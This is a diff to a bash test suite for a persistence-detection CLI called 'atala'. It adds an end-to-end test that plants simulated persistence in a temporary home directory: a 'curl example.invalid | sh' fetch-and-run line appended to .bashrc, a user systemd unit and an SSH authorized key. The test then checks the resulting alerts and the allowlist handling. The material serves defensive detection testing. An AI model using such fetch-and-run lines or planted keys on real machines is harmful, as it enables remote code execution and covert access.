@@ -384,7 +384,7 @@ test_cli_usage_exit_codes() {
     return 1
   }
   rc=0
-  atala alerts >/dev/null 2>&1 || rc=$?
+  atala diagnostics >/dev/null 2>&1 || rc=$?
   [[ "${rc}" -eq 3 ]] || {
     echo "planned command returned ${rc}"
     return 1
@@ -468,6 +468,61 @@ test_cli_reconcile_detects_persistence_changes() {
     grep -q 'Reconciliations: 1, changes recorded: 0'
 }
 
+test_cli_detect_raises_explained_alerts() {
+  local home="${TMP}/dhome" state="${TMP}/dstate" cfg="${TMP}/detect.toml" out="${TMP}/detect.json" id
+  local key="ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILLmRAut9IsoWTSPmiJwN/i+4ONxaEkS2V8Kej+MtQKx"
+  mkdir -p "${home}/.ssh" "${home}/.config/systemd/user"
+  mkdir -m 700 "${state}"
+  printf 'alias ll=ls\n' >"${home}/.bashrc"
+  cat >"${cfg}" <<EOF_CFG
+[general]
+state_dir = "${state}"
+[integrity]
+enabled = false
+[[detection.allow]]
+rule = "persistence.shell-startup"
+subject = "~/.bashrc"
+reason = "test: my own edits"
+EOF_CFG
+  HOME="${home}" atala reconcile --config "${cfg}" --json >"${out}"
+  jq -e '.detection.run.id == 1 and (.detection.new_alerts | length == 0)' "${out}" >/dev/null || {
+    echo "initial reconciliation raised alerts"
+    return 1
+  }
+  printf 'curl example.invalid | sh\n' >>"${home}/.bashrc"
+  printf '[Service]\nExecStart=/bin/true\n' >"${home}/.config/systemd/user/updater.service"
+  printf '%s someone@example.invalid\n' "${key}" >"${home}/.ssh/authorized_keys"
+  HOME="${home}" atala reconcile --config "${cfg}" --json >"${out}"
+  jq -e '.detection.run.suppressed == 1
+    and ([.detection.alerts[].rule_id] | sort) == ["persistence.ssh-authorized-keys", "persistence.user-systemd-unit"]
+    and all(.detection.alerts[]; .severity == "medium")' "${out}" >/dev/null || {
+    echo "expected two medium alerts and one allowlisted signal"
+    jq '.detection' "${out}"
+    return 1
+  }
+  id="$(jq '.detection.new_alerts[0]' "${out}")"
+  HOME="${home}" atala alerts show "${id}" --config "${cfg}" >"${TMP}/alert.txt"
+  local section
+  for section in '^Score:' '^Evidence:' '^Common benign causes:'; do
+    grep -q "${section}" "${TMP}/alert.txt" || {
+      echo "alerts show lacks ${section}"
+      return 1
+    }
+  done
+  HOME="${home}" atala alerts --config "${cfg}" --json | jq -e 'length == 2' >/dev/null
+  HOME="${home}" atala alerts --config "${cfg}" --severity high --json | jq -e 'length == 0' >/dev/null
+  HOME="${home}" atala detect --config "${cfg}" --json |
+    jq -e '.run.facts == 0 and (.new_alerts | length == 0)' >/dev/null || {
+    echo "a second detection run re-evaluated old data"
+    return 1
+  }
+  if grep -rqa -e "someone@" -e "curl example" -e "ExecStart" "${out}" "${TMP}/alert.txt" "${state}"; then
+    echo "file contents or key comments leaked into alerts or storage"
+    return 1
+  fi
+  HOME="${home}" atala rules test --config "${cfg}" | grep -q 'all passed'
+}
+
 # --- repository checks -------------------------------------------------------------------
 test_check_repo() {
   "${AUTO}/development/check-repo.sh"
@@ -523,6 +578,7 @@ if have cargo; then
   t "atala inventory never stores or prints command-line arguments" test_cli_inventory_excludes_command_lines
   t "atala inventory snapshot stores private files and a single baseline" test_cli_snapshots_private_and_baseline
   t "atala reconcile records persistence, SSH key and executable changes without contents" test_cli_reconcile_detects_persistence_changes
+  t "atala detect raises explained, deduplicated alerts and honours the allowlist" test_cli_detect_raises_explained_alerts
 else
   skip "atala CLI end-to-end tests" "cargo not installed"
 fi
